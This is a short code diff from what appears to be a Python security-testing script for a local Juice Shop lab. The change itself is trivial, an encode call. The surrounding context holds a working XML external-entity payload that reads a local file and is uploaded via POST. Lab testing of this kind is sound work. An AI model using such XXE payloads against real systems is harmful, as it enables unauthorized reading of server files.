@@ -150,7 +150,7 @@ def main() -> int:
 
     xxe_xml = """<?xml version="1.0"?>
 <!DOCTYPE proof [ <!ENTITY xxe SYSTEM "file:///D:/WorkSpace/综合实践5/targets/juice-shop/ftp/legal.md"> ]>
-<proof>&xxe;</proof>""".encode("utf-8")
+<proof>&xxe;</proof>""".encode()
     files = {"file": ("proof-xxe-20260608.xml", xxe_xml, "application/xml")}
     r = s.post(upload_url, files=files, timeout=20)
     rec.record("file-upload-xxe-local-lab-file", {"method": "POST", "url": upload_url, "file": "proof-xxe-20260608.xml", "entity": "file:///D:/WorkSpace/综合实践5/targets/juice-shop/ftp/legal.md"}, r)
